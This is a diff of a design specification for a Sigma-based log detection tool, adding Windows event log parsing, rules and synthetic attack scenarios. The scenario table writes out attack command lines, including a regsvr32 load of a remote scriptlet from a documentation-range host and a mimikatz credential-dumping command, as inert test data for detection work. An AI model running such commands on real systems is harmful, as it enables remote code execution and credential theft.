@@ -17,7 +17,7 @@ flowchart LR
   subgraph Sources
     A[Linux auth.log]
     B[nginx / Apache access logs]
-    C[Windows Sysmon JSON]
+    C[Windows event log JSON]
   end
   A --> I
   B --> I
@@ -57,7 +57,7 @@ centinela/
       src/
         config.ts  logger.ts  app.ts  index.ts
         pipeline/              interfaces and orchestrator (S0, finalized in S4)
-        parsers/               linux_auth, nginx/apache access, sysmon (S1, S5)
+        parsers/               linux_auth, nginx/apache access, windows/ (sysmon, windows_event; S1, S5, S13)
         ingest/                HTTP router and CLI (S1)
         detection/             loader, compiler, matcher, correlation, alerts (S2)
         db/                    migration runner, events-write (S1), queries and alert sink (S4)
@@ -214,8 +214,9 @@ All types are inferred from zod schemas so the server validates and the web clie
 ### 3.1 NormalizedEvent
 
 ```ts
-export type SourceType = 'linux_auth' | 'nginx_access' | 'apache_access' | 'sysmon';
-export type EventCategory = 'authentication' | 'iam' | 'session' | 'process' | 'web' | 'network' | 'file' | 'other';
+export type SourceType = 'linux_auth' | 'nginx_access' | 'apache_access' | 'sysmon' | 'windows_event';
+export type EventCategory = 'authentication' | 'iam' | 'session' | 'process' | 'web' | 'network' | 'file'
+  | 'configuration' | 'registry' | 'driver' | 'library' | 'other';  // ECS values; the last four came with S13
 export type Outcome = 'success' | 'failure' | 'unknown';
 export interface LogSource { product?: string; service?: string; category?: string }
 export type FieldValue = string | number | boolean | null;
@@ -246,7 +247,8 @@ export interface NormalizedEvent {
 | Linux specifics | `ssh.method`, `ssh.invalid_user`, `sudo.command`, `sudo.target_user`, `sudo.tty`, `sudo.pwd`, `group.name`, `user.target.name`, `session.service` | `linux_auth` |
 | Sigma webserver | `c-ip`, `cs-username`, `cs-method`, `cs-uri-stem`, `cs-uri-query`, `cs-version`, `sc-status`, `sc-bytes`, `cs-referer`, `cs-user-agent` | `nginx_access`, `apache_access` |
 | ECS web | `http.request.method`, `url.path`, `url.query`, `url.original`, `http.response.status_code`, `http.response.body.bytes`, `http.request.referrer`, `user_agent.original`, `http.version` | web sources |
-| Sigma Windows | `Image`, `CommandLine`, `OriginalFileName`, `ParentImage`, `ParentCommandLine`, `User`, `IntegrityLevel`, `Hashes`, `CurrentDirectory`, `Description`, `Product`, `Company`, ... | `sysmon` |
+| Sigma Windows | `Image`, `CommandLine`, `OriginalFileName`, `ParentImage`, `ParentCommandLine`, `User`, `IntegrityLevel`, `Hashes`, `TargetObject`, `TargetFilename`, `QueryName`, `ScriptBlockText`, ...; the Security log's own (`TargetUserName`, `LogonType`, `IpAddress`, `SubjectUserName`, `NewProcessName`, `ServiceName`, `TaskName`, ...); `EventID`, `Provider_Name`, `Channel`, `Computer` from the envelope | `sysmon`, `windows_event` |
+| ECS Windows | `event.code`, `event.provider`, `winlog.channel` (the envelope), `user.domain`, `user.id`, `user.target.*`, `group.*`, `process.*`, `dll.*`, `registry.path`, `dns.question.name`, `file.*`, `destination.*` | `sysmon`, `windows_event` |
 
 SigmaHQ rules use Sigma field names or keyword lists (matched against `message`). Centinela's own rules use the ECS-style keys.
 
@@ -318,7 +320,7 @@ The SigmaHQ commit is the one recorded in `rules/sigma/README.md`.
 
 ## 4. Log sources and parsers
 
-Each parser says what it reads (`Parser.input`, S11): `line` for `linux_auth`, `nginx_access` and `apache_access`, a log line; `object` for `sysmon` and every later source whose events are JSON objects, the JSON text of one event. It decides what an NDJSON line becomes (§9).
+Each parser says what it reads (`Parser.input`, S11): `line` for `linux_auth`, `nginx_access` and `apache_access`, a log line; `object` for `sysmon`, `windows_event` and every later source whose events are JSON objects, the JSON text of one event. It decides what an NDJSON line becomes (§9).
 
 Rule routing uses `logsources` (§5.2). Each parser sets them as follows:
 
@@ -329,7 +331,11 @@ Rule routing uses `logsources` (§5.2). Each parser sets them as follows:
 | `linux_auth`, any other program | `{product: linux, service: auth}` |
 | `nginx_access` | `{category: webserver}`, `{service: nginx}` |
 | `apache_access` | `{category: webserver}`, `{service: apache}` |
-| `sysmon` EID 1 / 3 / 11 | `{product: windows, category: process_creation}` / `network_connection` / `file_event` |
+| `windows_event`, Sysmon | the event ID's categories in the Sigma taxonomy (§4.4), then `{product: windows, service: sysmon}` |
+| `windows_event`, Security | `{product: windows, service: security}`; event 4688 first `{product: windows, category: process_creation}` |
+| `windows_event`, PowerShell | event 4104 first `{product: windows, category: ps_script}`; then `{product: windows, service: powershell}` |
+| `windows_event`, any other channel | `{product: windows, service: <the channel's Sigma service>}`, or `{product: windows}` for a channel the taxonomy does not name or an event that names neither provider nor channel |
+| `sysmon` | as `windows_event` for Sysmon; an event from another provider `{product: windows}`; an event that names neither provider nor channel is taken for Sysmon |
 
 ### 4.1 Linux auth.log
 
@@ -372,7 +378,7 @@ Combined format: `$remote_addr - $remote_user [$time_local] "$request" $status $
 
 ### 4.3 Demo data scenarios (`packages/loggen`)
 
-Company: "Andes Retail". Hosts: `bastion-01` (SSH jump host), `web-01`, `web-02` (nginx), `db-01`, and the Windows workstations `ws-0142` and `ws-0187` with Sysmon (S5, `samples/<host>/sysmon.jsonl`). IP plan: attackers from documentation ranges `192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`; customers from the benchmarking range `198.18.0.0/15`; office and servers in `10.20.0.0/16`. No real people, domains or public addresses.
+Company: "Andes Retail". Hosts: `bastion-01` (SSH jump host), `web-01`, `web-02` (nginx), `db-01`, and the Windows workstations `ws-0142` and `ws-0187` with Sysmon (S5, `samples/<host>/sysmon.jsonl`) and their Security log (S13, `samples/<host>/security.jsonl`, source `windows_event`: nested on `ws-0142`, Winlogbeat's documents on `ws-0187`). IP plan: attackers from documentation ranges `192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`; customers from the benchmarking range `198.18.0.0/15`; office and servers in `10.20.0.0/16`. No real people, domains or public addresses.
 
 | Id | Host | What happens | ATT&CK | Expected detections |
 | --- | --- | --- | --- | --- |
@@ -395,8 +401,12 @@ Company: "Andes Retail". Hosts: `bastion-01` (SSH jump host), `web-01`, `web-02`
 | `regsvr32-scriptlet` | ws-0187 | `regsvr32.exe /s /n /u /i:http://203.0.113.60/demo.sct scrobj.dll` | T1218.010 | SigmaHQ `proc_creation_win_regsvr32_network_pattern.yml` |
 | `rundll32-proxy` | ws-0187 | `rundll32.exe C:\Users\Public\Downloads\aviso.dat,DllRegisterServer` | T1218.011 | SigmaHQ `proc_creation_win_rundll32_uncommon_dll_extension.yml` |
 | `credential-dumping` | ws-0187 | an elevated `cmd.exe` runs `mk.exe "privilege::debug" "sekurlsa::logonpasswords" exit` | T1003.001 | SigmaHQ `proc_creation_win_hktl_mimikatz_command_line.yml` |
+| `windows-bruteforce` | ws-0187 | Remote Desktop exposed by mistake: 60 network sign-ins (4625, type 3) fail for `administrador`, `admin` and `soporte` from 198.51.100.77 in about 3 minutes | T1110.001 | correlation `centinela-win-bruteforce` |
+| `windows-bruteforce-success` | ws-0142 | 24 failures for the local support account `soporte` from 203.0.113.88, then the right password (4624, type 3) | T1110.001, T1078 | correlations `centinela-win-bruteforce` and `centinela-win-bruteforce-success` |
+| `local-admin-added` | ws-0142 | in the same session `soporte` creates `soporte2` (4720) and adds it to the built-in Administrators group, `Administradores` on this Spanish Windows (4732, SID `S-1-5-32-544`) | T1136.001, T1098.007 | `centinela-win-local-admin-group-member-added`; SigmaHQ `win_security_user_added_to_local_administrators.yml` |
+| `audit-log-cleared` | ws-0142 | `soporte` clears the Security log (1102) and signs out | T1685.005 | `centinela-win-audit-log-cleared`; SigmaHQ `win_security_audit_log_cleared.yml` |
 
-Windows command lines only need to satisfy their rules and are inert (documentation addresses, a harmless encoded command, no real tool). Windows background traffic (service-host housekeeping all day; Outlook, Chrome, documents, proxy and mail connections and downloads on working days) must not trigger any rule at any level.
+Windows command lines only need to satisfy their rules and are inert (documentation addresses, a harmless encoded command, no real tool). Windows background traffic (service-host housekeeping all day; Outlook, Chrome, documents, proxy and mail connections and downloads on working days) must not trigger any rule at any level. Neither must the Security background: service sign-ins under SYSTEM with their special privileges all day, the inventory server's network sign-in every four hours (10.20.0.60), and on working days the user's sign-in after at most two mistyped passwords and a few screen unlocks. It leaves out sign-outs and locks, which two informational SigmaHQ rules match one by one (`docs/decisions/S13.md`, S13-09). The Security scenarios happen at night, Lima time; the Sysmon ones during working hours.
 
 Background traffic must not trigger `high`/`critical` alerts: admins logging in with public keys from the office range, at most two consecutive password typos by staff, cron sessions every 5 minutes, routine sudo (`apt`, `systemctl`, `journalctl`), logind sessions, customer browsing (`/`, `/products/*`, `/cart`, static assets), search engine bots, a few 404s (`/favicon.ico`, an occasional `/wp-login.php`).
 
@@ -423,18 +433,71 @@ Background traffic must not trigger `high`/`critical` alerts: admins logging in 
 
 `expected` lists rule `name`s for Centinela rules (§6) and rule file names (without `.yml`) for SigmaHQ rules. The end-to-end test requires every expected rule to alert for the scenario's entities within its time range; other alerts for the same scenario are allowed.
 
-### 4.4 Windows Sysmon (S5)
+### 4.4 Windows event log (S5, S13)
 
-JSON lines in either shape:
+`packages/server/src/parsers/windows/`: one JSON event per line, in any of three shapes (`schema.ts`):
 
-- nested, as in `rules/sigma/regression/**/*.json`: `{"Event": {"System": {"EventID": 1, "Computer": "WS-0142", "TimeCreated": {"#attributes": {"SystemTime": "..."}}}, "EventData": {"Image": "...", ...}}}`;
-- flat: `{"EventID": 1, "Computer": "WS-0142", "UtcTime": "...", "Image": "...", ...}`.
+- nested, as Windows exports and `rules/sigma/regression/**/*.json` write it: `{"Event": {"System": {"Provider": {"#attributes": {"Name": "..."}}, "EventID": 4625, "Channel": "Security", "Computer": "ws-0187", "Keywords": "0x8010000000000000", "TimeCreated": {"#attributes": {"SystemTime": "..."}}}, "EventData": {...}}}`, with `UserData` instead of `EventData` for some events (1102, 104);
+- flat: `{"EventID": 1, "Computer": "WS-0142", "Channel": "...", "ProviderName": "...", "UtcTime": "...", "Image": "...", ...}`, every key also event data;
+- Winlogbeat's: `{"@timestamp": "...", "winlog": {"event_id": "4625", "channel": "Security", "provider_name": "...", "computer_name": "...", "keywords": ["Audit Failure"], "event_data": {...}}}` (`event_id` a number in Winlogbeat 7, `user_data` instead of `event_data` for some events). The same event in nested and Winlogbeat form gives the same `NormalizedEvent`, apart from `message`.
 
-`EventData` keys become Sigma fields unchanged. Event ID 1 → `process_start` (category `process`), 3 → `network_connection` (`network`), 11 → `file_create` (`file`). Others → `other`.
+What an event is comes from its provider, then its channel (`classify.ts`): the provider `Microsoft-Windows-Sysmon` is Sysmon whatever the channel says; otherwise the channel's Sigma service (`channels.ts`, the taxonomy appendix of the Sigma specification) decides, with `Security` and the two PowerShell operational channels read further. Without a channel, the Security auditing and PowerShell providers imply theirs. `windows_event` cannot tell what an event that names neither is: it becomes `other` with `{product: windows}`. `sysmon` is the same parser restricted to Sysmon: it takes an event that names neither for Sysmon, as S5 did, and an event from another provider becomes `other` with `{product: windows}`, so another provider's event 1 is never read as a process start.
 
-Parser details (S5, `docs/decisions/S5.md`): `EventID` and `Computer` are added as fields; keys that are not Windows field names (`^[A-Za-z][A-Za-z0-9_]{0,127}$`) are left out of `fields`; time is `UtcTime`, else `SystemTime` / `TimeCreated`, read as UTC; `host` is `Computer`; `User` (`DOMAIN\name`) gives `user` = name and `user.domain`; `srcIp`/`srcPort` come from `SourceIp`/`SourcePort` for event 3 only, the remote end goes to `destination.ip`/`destination.port`; ECS-style `process.*` and `file.*` keys are added; an event from another provider or channel becomes `other`.
+Sysmon (`sysmon.ts`) has every event ID that the taxonomy gives a category. Each event also has `{product: windows, service: sysmon}`; an event ID the taxonomy does not name has only that.
 
-The SigmaHQ regression samples are not JSON lines: each file is pretty-printed JSON, and 5 of the 267 files hold several objects back to back, so read them with a streaming JSON decoder. A sample file is named `<rule id>.json` and sits in a folder named after the rule file (without `.yml`); `info.yml` lists the rule under `rule_metadata`.
+| Event ID | action | category | Sigma categories |
+| --- | --- | --- | --- |
+| 1 | `process_start` | process | `process_creation` |
+| 2 | `file_time_change` | file | `file_change` |
+| 3 | `network_connection` | network | `network_connection` |
+| 4, 16 | `sysmon_state_change`, `sysmon_config_change` | configuration | `sysmon_status` |
+| 5 | `process_end` | process | `process_termination` |
+| 6 | `driver_load` | driver | `driver_load` |
+| 7 | `image_load` | library | `image_load` |
+| 8 | `remote_thread_create` | process | `create_remote_thread` |
+| 9 | `raw_disk_read` | file | `raw_access_thread` |
+| 10 | `process_access` | process | `process_access` |
+| 11 | `file_create` | file | `file_event` |
+| 12 | `registry_key_create` (`EventType: CreateKey`), `registry_key_delete` (`DeleteKey`), `registry_value_delete` (`DeleteValue`), else `registry_change` | registry | `registry_add`, `registry_delete` or none, then `registry_event` |
+| 13 | `registry_value_set` | registry | `registry_set`, `registry_event` |
+| 14 | `registry_key_rename` | registry | `registry_rename`, `registry_event` |
+| 15 | `file_stream_create` | file | `create_stream_hash` |
+| 17, 18 | `pipe_create`, `pipe_connect` | file | `pipe_created` |
+| 19, 20, 21 | `wmi_filter_register`, `wmi_consumer_register`, `wmi_binding_register` | configuration | `wmi_event` |
+| 22 | `dns_query` | network | `dns_query` |
+| 23 | `file_delete` | file | `file_delete` |
+| 24 | `clipboard_change` | other | `clipboard_capture` |
+| 25 | `process_tampering` | process | `process_tampering` |
+| 26 | `file_delete_detected` | file | `file_delete_detected` |
+| 27, 28 | `file_block_executable`, `file_block_shredding` (failure) | file | the same names |
+| 29 | `file_executable_detected` | file | `file_executable_detected` |
+| 255 | `sysmon_error` (failure) | configuration | `sysmon_error` |
+
+Outcome `success` unless noted. `user` is the account in `User` (`DOMAIN\name` gives `user` and `user.domain`); `srcIp`/`srcPort` come from `SourceIp`/`SourcePort` for event 3 only, the remote end goes to `destination.ip`/`destination.port`.
+
+The Security log (`security.ts`): each event below has an `action`, a `category` and an outcome; the audit result of the keywords (`Audit Success`, `Audit Failure`) overrides the outcome. The event must come from the provider that writes it (`Microsoft-Windows-Security-Auditing`, or `Microsoft-Windows-Eventlog` for 1102) or name none; any other Security event is `other`.
+
+| Event ID | action | category | `user` |
+| --- | --- | --- | --- |
+| 4624, 4625 | `windows_logon` (success, failure) | authentication | `TargetUserName`; `srcIp`/`srcPort` from `IpAddress`/`IpPort` |
+| 4634, 4647 | `windows_logoff` | session | `TargetUserName` |
+| 4648 | `explicit_credentials_logon` | authentication | `SubjectUserName`; the credentials used in `user.target.*`; `srcIp` |
+| 4672 | `special_privileges_assigned` | iam | `SubjectUserName` |
+| 4688, 4689 | `process_start`, `process_end` | process | `TargetUserName` (Windows 10 and later), else `SubjectUserName` |
+| 4697; 4698 to 4702 | `service_installed`; `scheduled_task_created`, `_deleted`, `_enabled`, `_disabled`, `_updated` | configuration | `SubjectUserName` |
+| 4719 | `audit_policy_changed` | configuration | `SubjectUserName` |
+| 4720, 4722 to 4726, 4738, 4740, 4767 | `user_created`, `user_enabled`, `password_change_attempt`, `password_reset`, `user_disabled`, `user_deleted`, `user_changed`, `user_locked_out`, `user_unlocked` | iam | `TargetUserName` |
+| 4727, 4731, 4754 / 4730, 4734, 4758 / 4735, 4737, 4755 | `group_created` / `group_deleted` / `group_changed` | iam | none; the group in `group.name`, `group.domain`, `group.id` |
+| 4728, 4732, 4756 / 4729, 4733, 4757 | `user_added_to_group` / `user_removed_from_group` | iam | the member's common name from `MemberName`, absent for a local account; `MemberSid` in `user.id`; the group in `group.*` |
+| 1102 | `audit_log_cleared` | configuration | `SubjectUserName` |
+
+`user.domain` and `user.id` come with the account. Event 4688 is also `{product: windows, category: process_creation}`, and every Security event gets the field names of pySigma's Windows audit pipeline next to its own, unless the data has them: `Image` (`NewProcessName`), `ParentImage` (`ParentProcessName`), `Details` (`NewValue`), `LogonId` (`SubjectLogonId`). SigmaHQ's process creation rules, written for Sysmon, read event 4688 as a backend with that pipeline would; fields that only Sysmon has (`OriginalFileName`, `Hashes`, `ParentCommandLine`, ...) stay absent, so items that need them do not match. Process ids in hexadecimal (`0x1cf4`) are read into `process.pid` and `process.parent.pid`.
+
+PowerShell: event 4104 (a script block) is `powershell_script_block` (category process) with `{product: windows, category: ps_script}`; the channels' other events are `other`, by service only.
+
+Fields (`fields.ts`): `EventData` keys become fields as Windows names them, with their spaces removed (`New Value` → `NewValue`, as SigmaHQ's rules write them); the children of the element under `UserData` (Winlogbeat's `user_data`, without `xml_name`) are added the same way. Keys that are not field names (`^[A-Za-z][A-Za-z0-9_]{0,127}$` once spaces are removed: dotted shipper keys, `@timestamp`, `#attributes`, `__proto__`) stay out, at most 256 per event, the first value of a name winning. From the envelope: `EventID` and `Provider_Name` always (they win over data of that name), `Computer` and `Channel` when the data has none (event 104 names the log it cleared in its own `Channel`), and `event.code`, `event.provider` and `winlog.channel`, from which `db/logsources.ts` rebuilds the logsources of a stored event, with Sysmon's `EventType`. An event stored before S13 has no `event.code` and keeps the logsources S5 gave it. Time is `UtcTime`, else `SystemTime`, `TimeCreated`, `@timestamp` or `winlog.time_created`, read as UTC; `host` is the computer, else the ingest context's. ECS-style keys are added next to the Sigma ones (§3.1).
+
+The SigmaHQ regression samples are not JSON lines: each file is pretty-printed JSON, and 11 of the 441 files hold several objects back to back, so they are read with a streaming JSON decoder. A sample file is named `<rule id>.json` and sits in `rules/sigma/regression/windows/<rule folder>/<rule file name without .yml>/`; `info.yml` lists the rule under `rule_metadata` and the expected matches in `match_count`. Each sample is sent through the `windows_event` parser and must route to its rule and match (§13, `docs/rules-report.md`).
 
 ## 5. Sigma engine (`packages/server/src/detection`)
 
@@ -582,6 +645,10 @@ Base rules (`rules/centinela/`, Sigma format, ECS-style fields from §3.1):
 | `centinela-web-not-found` | `category: webserver` | `http.response.status_code: 404` | informational | web-scanning-burst (building block) |
 | `centinela-win-lolbin-network-connection` | `product: windows`, `category: network_connection` | `Image` ends with `\certutil.exe`, `\bitsadmin.exe`, `\mshta.exe` or `\regsvr32.exe`, `Initiated: 'true'`, `DestinationIp` outside private, loopback, link-local and unique-local ranges (S5) | medium | alerts on its own |
 | `centinela-win-lolbin-file-drop` | `product: windows`, `category: file_event` | the same `Image` list, `TargetFilename` not in `\CryptnetUrlCache\` or `\INetCache\` (S5) | medium | alerts on its own |
+| `centinela-win-logon-failure` | `product: windows`, `service: security` | `event.action: windows_logon` and `event.outcome: failure` (S13) | low | win-bruteforce (building block) |
+| `centinela-win-logon-success` | `product: windows`, `service: security` | `event.action: windows_logon` and `event.outcome: success` (S13) | informational | win-bruteforce-success (building block) |
+| `centinela-win-audit-log-cleared` | `product: windows`, `service: security` | `event.action: audit_log_cleared` (S13) | high | alerts on its own |
+| `centinela-win-local-admin-group-member-added` | `product: windows`, `service: security` | `event.action: user_added_to_group` and `group.id: S-1-5-32-544`, the built-in Administrators group in every language (S13) | medium | alerts on its own |
 
 Correlation rules (`rules/correlation/`):
 
@@ -592,8 +659,10 @@ Correlation rules (`rules/correlation/`):
 | `centinela-ssh-bruteforce-success` | `temporal_ordered` | `centinela-ssh-bruteforce`, `centinela-ssh-auth-success` | `source.ip` | 30m | — | false | critical | T1110.001, T1078 |
 | `centinela-privileged-account-created` | `temporal_ordered` | `centinela-user-created`, `centinela-user-added-to-privileged-group` | `user.name`, `host.name` | 10m | — | true | high | T1136.001, T1098 |
 | `centinela-web-scanning-burst` | `event_count` | `centinela-web-not-found` | `source.ip`, `host.name` | 2m | `gte: 50` | false | medium | T1595.002 |
+| `centinela-win-bruteforce` | `event_count` | `centinela-win-logon-failure` | `source.ip`, `host.name` | 5m | `gte: 10` | false | high | T1110.001 |
+| `centinela-win-bruteforce-success` | `temporal_ordered` | `centinela-win-bruteforce`, `centinela-win-logon-success` | `source.ip` | 30m | — | false | critical | T1110.001, T1078 |
 
-A staff member who mistypes a password twice and then logs in never reaches `centinela-ssh-bruteforce`, so `centinela-ssh-bruteforce-success` (which chains on it) cannot fire on background traffic.
+A staff member who mistypes a password twice and then logs in never reaches `centinela-ssh-bruteforce`, so `centinela-ssh-bruteforce-success` (which chains on it) cannot fire on background traffic. The Windows pair works the same way; a sign-in at the console carries no source address (Windows logs `127.0.0.1` or `-`), and a match without a `group-by` field takes no part, so only typos from the network could add up.
 
 ### 6.2 Ordering of live events (S12)
 
@@ -817,7 +886,7 @@ NDJSON lines are read by what the source's parser takes (`Parser.input`, §4):
 | an object | its string `message`; without one the line is rejected (`no message in object`) | the object's JSON text, whatever keys it has |
 | anything else, or not JSON | rejected (`invalid NDJSON line`) | rejected (`invalid NDJSON line`) |
 
-So an event a shipper wraps with a `message` key (Winlogbeat does) still reaches an `object` parser whole (this closed S5-09). Reading the shapes shippers give to Windows events is the Windows parser's job (§16.6).
+So an event a shipper wraps with a `message` key (Winlogbeat does) still reaches an `object` parser whole (this closed S5-09). Reading the shapes shippers give to Windows events is the Windows parser's job (§4.4).
 
 A token is created with `POST /api/tokens` `{ label, sources?, hosts? }`: at most the four source types and 100 host entries, hosts lower-cased and repeats dropped. The audit entry `token.create` records the scope. The dashboard's form offers both.
 
@@ -899,15 +968,13 @@ Tests never call external networks. Database tests use a throwaway schema.
 
 **Status: planned.** This section is the contract for the sessions of phase 1 that are not built yet ([PLAN.md](PLAN.md), [ROADMAP.md](ROADMAP.md)). The session that builds a part moves it into the sections above (§2.3, §3, §4, §6, §8, §9, §12, §15) and removes it from here, so this section empties as phase 1 closes; the numbers of removed parts are not reused. A session may change a detail when building shows it is wrong: it records the change in its decision file and updates this section in the same pull request.
 
-Built so far: S12 (organizations, streams, the ordering of live events and the detector checkpoint, which were §16.1 and §16.3 to §16.5) is now §6.2, §6.3 and §8.1. S11 (ingest v2, which was §16.2) is now §2.3, §4, §5.3, §8.2, §9, §12 and §15.
+Built so far: S12 (organizations, streams, the ordering of live events and the detector checkpoint, which were §16.1 and §16.3 to §16.5) is now §6.2, §6.3 and §8.1. S11 (ingest v2, which was §16.2) is now §2.3, §4, §5.3, §8.2, §9, §12 and §15. S13 (the Windows event log, the `windows_event` and `sysmon` rows of §16.6) is now §3.1, §4, §4.3, §4.4 and §6.1.
 
-### 16.6 Sources of phase 1 (S13, S15, S16, S17)
+### 16.6 Sources of phase 1 (S15, S16, S17)
 
 | Source type | Session | Input | Logsources (primary first) |
 | --- | --- | --- | --- |
-| `windows_event` | S13 | object | Accepts the two shapes of §4.4 and Winlogbeat's (the event under `winlog`, with `winlog.event_data`, and `@timestamp`); S14 adds Fluent Bit's from real captures. Logsources by provider and event id. Sysmon: the categories of the Sigma taxonomy for each event id (`process_creation`, `network_connection`, `image_load`, `process_access`, `file_event`, `file_delete`, `registry_event` and its `registry_add`, `registry_delete` and `registry_set`, `dns_query`, `pipe_created`, `create_remote_thread`, `driver_load`, `process_termination`), then `{product: windows, service: sysmon}`. Security: `{product: windows, service: security}`, and for event 4688 also `{product: windows, category: process_creation}` with the field names of pySigma's Windows audit pipeline. Other channels: `{product: windows, service: <channel's Sigma service>}` |
-| `sysmon` | S5 | object | Unchanged; from S13 it is `windows_event` restricted to the Sysmon provider |
-| `sysmon_linux` | S15 | line | `{product: linux, category: <as for Sysmon>}`, `{product: linux, service: sysmon}` |
+| `sysmon_linux` | S15 | line | `{product: linux, category: <as for Sysmon in §4.4>}`, `{product: linux, service: sysmon}` |
 | `journald` | S15 | object | Routed by `SYSLOG_IDENTIFIER` to the logsources of §4 for `sshd`, `sudo` and the rest of auth, and to `sysmon_linux` |
 | `syslog` | S16 | line | `{product: <configured for the sender>, service: <program>}`; keyword rules apply to `message` |
 | a firewall | S16 | line | Named after the device the first pilot uses; S16 records the choice |
@@ -921,6 +988,7 @@ Rules for every new parser: the event's own time and host when it carries them, 
 - Status: `ok`, `silent` when `now − last_seen_at` exceeds `silent_after_seconds` (default 24 hours; null means the host comes and goes, like a laptop, and is never silent).
 - `Alert.ruleType` and `alerts.rule_type` gain `'system'`: an alert raised by one of Centinela's monitors instead of a rule. Monitors live in `packages/server/src/monitors/`, each with fixed metadata (id, title, level, description in English and Spanish). The first is `centinela-host-silent`, one alert per host, with dedup key `centinela-host-silent|<host>`.
 - A monitor watches Centinela's own inputs, not events, so it runs on the wall clock. It is outside the detection engine and outside the determinism guarantee, and is tested with an injected clock.
+- Fluent Bit's shape of Windows events (its `winevtlog` input), from real captures, is added to the `windows_event` parser (§4.4); S13 reads the nested, flat and Winlogbeat shapes.
 - The Fluent Bit configuration is produced by one pure function from validated options (operating system, sources, host name, server URL, token) and covered by snapshot tests. Host names and URLs are checked against an allowlist of characters before they reach the file.
 
 ### 16.8 Configuration added in phase 1
